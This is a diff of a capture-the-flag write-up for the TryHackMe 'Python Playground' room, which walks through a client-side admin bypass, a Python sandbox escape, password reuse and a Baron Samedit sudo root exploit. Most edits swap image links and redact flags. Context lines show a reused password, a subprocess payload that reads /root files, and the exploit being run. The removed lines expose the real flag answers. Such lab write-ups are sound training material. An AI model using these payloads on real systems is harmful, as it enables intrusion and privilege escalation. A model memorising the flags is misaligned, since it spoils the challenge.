@@ -17,10 +17,10 @@ tags:
   - "Privilege-Escalation"
   - "RCE"
 excerpt: "Chaining a client-side double base-26 admin backdoor, a substring-blacklist Python sandbox escape into a root docker container, and password reuse into the host for a Baron Samedit (CVE-2021-3156) root shell."
-readTime: "14 min"
 rating: 4.8
 hasAutoScript: true
 url: "https://asbawy.com/writeups/thm-pythonplayground"
+description: "TryHackMe Python Playground, step by step: a hidden admin login, a Python sandbox escape into a container, and Baron Samedit for root on the host."
 ---
 
 import { Callout } from "@/components/Callout";
@@ -92,11 +92,11 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 The landing page advertises a sandbox that keeps hackers out with a "foolproof blacklist":
 
-![Secure Python Playground homepage](https://i.imgur.com/xN0fKWS.png)
+![Secure Python Playground homepage](/images/thm-pythonplayground/xN0fKWS.webp)
 
 The `Login` and `Sign up` links both lead to dead stub pages - the developers moved the real product "behind admin":
 
-![Login page is a dead stub](https://i.imgur.com/GorsvQs.png)
+![Login page is a dead stub](/images/thm-pythonplayground/GorsvQs.webp)
 
 ### Directory Fuzzing
 
@@ -125,7 +125,7 @@ signup.html           (Status: 200) [Size: 549]
 // I suck at server side code, luckily I know how to make things secure without it - Connor
 ```
 
-![Connor's Secret Admin Backdoor](https://i.imgur.com/MIN0Vu4.png)
+![Connor's Secret Admin Backdoor](/images/thm-pythonplayground/MIN0Vu4.webp)
 
 The validation is **entirely client-side**. The username is compared against a literal, and the password is double-encoded before being checked against a hardcoded digest:
 
@@ -191,7 +191,7 @@ spaghetti1245
 
 Correct credentials drop us into **Python Playground! - By Connor**, a source-level code runner:
 
-![Hidden admin testing panel](https://i.imgur.com/UZXiHe7.png)
+![Hidden admin testing panel](/images/thm-pythonplayground/UZXiHe7.webp)
 
 A benign run confirms both execution and output reflection:
 
@@ -203,7 +203,7 @@ print(1+1)
 Exit code 0
 ```
 
-![Benign python executes and reflects stdout](https://i.imgur.com/zHK3qxp.png)
+![Benign python executes and reflects stdout](/images/thm-pythonplayground/zHK3qxp.webp)
 
 The moment the interpreter wants something interesting, the wall appears:
 
@@ -213,7 +213,7 @@ import os; print(os.listdir("."))
 Security threat detected!
 ```
 
-![Blacklist denial on a plain import](https://i.imgur.com/alQj8Ox.png)
+![Blacklist denial on a plain import](/images/thm-pythonplayground/alQj8Ox.webp)
 
 ---
 
@@ -273,7 +273,7 @@ With the filter understood, honest command execution is one line:
 print(__import__('subprocess').getoutput('id; cat /root/flag1.txt'))
 ```
 
-![Command execution inside the container reads flag 1](https://i.imgur.com/7i9m3og.png)
+![Command execution inside the container reads flag 1](/images/thm-pythonplayground/7i9m3og.webp)
 
 <Callout type="warning">
   The python interpreter spawned by the Node app runs as **root** - no container-user sacrifice
@@ -282,10 +282,7 @@ print(__import__('subprocess').getoutput('id; cat /root/flag1.txt'))
   out of the container still needs a second account on the host.
 </Callout>
 
-<SpoilerFlag
-  label="Flag 1 - Docker Container Root (/root/flag1.txt)"
-  flag="THM{7e0b5cf043975e3c104a458a8d4f6f2f}"
-/>
+<SpoilerFlag label="Flag 1 - Docker Container Root (/root/flag1.txt)" />
 
 ---
 
@@ -307,7 +304,7 @@ IP address       HW type     Flags       HW address            Mask     Device
 172.17.0.1       0x1         0x2         02:42:b2:86:70:b6     *        eth0
 ```
 
-![Docker network exposes a single live peer, the gateway](https://i.imgur.com/d392KOL.png)
+![Docker network exposes a single live peer, the gateway](/images/thm-pythonplayground/d392KOL.webp)
 
 <Callout type="info">
   `playgroundweb` is a docker container on `172.17.0.0/16`, and `172.17.0.1` (which serves SSH and
@@ -329,10 +326,7 @@ uid=1000(connor) gid=1000(connor) groups=1000(connor)
 cat ~/flag2.txt
 ```
 
-<SpoilerFlag
-  label="Flag 2 - Host User (/home/connor/flag2.txt)"
-  flag="THM{69a36d6f9da10d23ca0dbfdf6e691ec5}"
-/>
+<SpoilerFlag label="Flag 2 - Host User (/home/connor/flag2.txt)" />
 
 ---
 
@@ -374,10 +368,7 @@ cd /tmp && printf 'id; cat /root/flag3.txt\n' | timeout 90 python3 thm_pg_baron.
 uid=0(root) gid=0(root) groups=0(root),1000(connor)
 ```
 
-<SpoilerFlag
-  label="Flag 3 - Host Root (/root/flag3.txt)"
-  flag="THM{be3adc69c25ad14eb79da4eb57925ad1}"
-/>
+<SpoilerFlag label="Flag 3 - Host Root (/root/flag3.txt)" />
 
 ---
 
@@ -399,9 +390,9 @@ This whole chain was scripted end to end - client-side decode, sandbox probe, fi
 <TerminalReplay
   title="thm_pythonplayground_solve.py"
   flags={[
-    { label: "Flag 1 (Container Root)", flag: "THM{7e0b5cf043975e3c104a458a8d4f6f2f}" },
-    { label: "Flag 2 (Host User)", flag: "THM{69a36d6f9da10d23ca0dbfdf6e691ec5}" },
-    { label: "Flag 3 (Host Root)", flag: "THM{be3adc69c25ad14eb79da4eb57925ad1}" },
+    { label: "Flag 1 (Container Root)", flag: "THM{...}" },
+    { label: "Flag 2 (Host User)", flag: "THM{...}" },
+    { label: "Flag 3 (Host Root)", flag: "THM{...}" },
   ]}
   flagSummary={[
     "The sandbox filter is a set of substring checks - __import__ never matches 'import '.",
@@ -451,7 +442,7 @@ This whole chain was scripted end to end - client-side decode, sandbox probe, fi
       command: "connor/spaghetti1245 against host SSH (paramiko)",
       output: [
         { text: "[+] uid=1000(connor) gid=1000(connor) groups=1000(connor)", color: "green" },
-        { text: "[+] flag2 read: THM{69a36d6f9da10d23ca0dbfdf6e691ec5}", color: "green" },
+        { text: "[+] flag2 read: THM{...}", color: "green" },
       ],
       delayAfter: 600,
     },
@@ -461,7 +452,7 @@ This whole chain was scripted end to end - client-side decode, sandbox probe, fi
       output: [
         { text: "[+] exploit shipped -> /tmp/thm_pg_baron.py", color: "blue" },
         { text: "uid=0(root) gid=0(root) groups=0(root),1000(connor)", color: "green" },
-        { text: "THM{be3adc69c25ad14eb79da4eb57925ad1}", color: "magenta" },
+        { text: "THM{...}", color: "magenta" },
       ],
       delayAfter: 500,
     },
@@ -478,7 +469,7 @@ This whole chain was scripted end to end - client-side decode, sandbox probe, fi
 
 ## References
 
-- [Qualys - Baron Samedit: Heap-based Buffer Overflow in Sudo (CVE-2021-3156)](https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-editing-based-privilege-escalation-vulnerability-in-sudo.txt)
+- [Qualys - Baron Samedit: Heap-based Buffer Overflow in Sudo (CVE-2021-3156)](https://www.qualys.com/2021/01/26/cve-2021-3156/baron-samedit-heap-based-overflow-sudo.txt)
 - [worawit/CVE-2021-3156 - Pure-Python Baron Samedit exploits](https://github.com/worawit/CVE-2021-3156)
-- [HackTricks - Python Sandbox Escape & Bypass Techniques](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection/python-sandbox-escape)
+- [HackTricks - Python Sandbox Escape & Bypass Techniques](https://hacktricks.wiki/en/generic-methodologies-and-resources/python/bypass-python-sandboxes/index.html)
 - [glibc - Name Service Switch (nsswitch.conf) internals](https://www.gnu.org/software/libc/manual/html_node/Name-Service-Switch.html)
